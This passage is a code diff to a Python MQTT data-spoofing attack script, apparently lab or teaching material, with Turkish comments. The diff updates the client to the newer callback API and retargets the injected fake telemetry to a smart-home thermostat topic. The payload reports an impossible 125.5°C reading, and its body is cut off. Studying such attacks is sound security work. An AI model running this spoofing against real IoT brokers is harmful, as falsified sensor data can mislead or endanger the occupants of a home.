@@ -9,7 +9,7 @@ BROKER_PORT = 1883
 CLIENT_ID = "Attacker_Data_Spoofer"
 
 def run_spoofing_attack():
-    client = mqtt.Client(client_id=CLIENT_ID)
+    client = mqtt.Client(mqtt.CallbackAPIVersion.VERSION2, client_id=CLIENT_ID)
     
     try:
         print("[*] Hedef broker'a bağlanılıyor...")
@@ -19,7 +19,7 @@ def run_spoofing_attack():
         sys.exit(1)
 
     # Hedef topic: Termostat sıcaklık yayını
-    topic = "smart_home/thermostat/telemetry"
+    topic = "smart_home/living_room/thermostat"
 
     # Saldırı Yükü: Fiziksel sınır dışı (125.5°C) sahte veri enjeksiyonu
     spoofed_payload = {
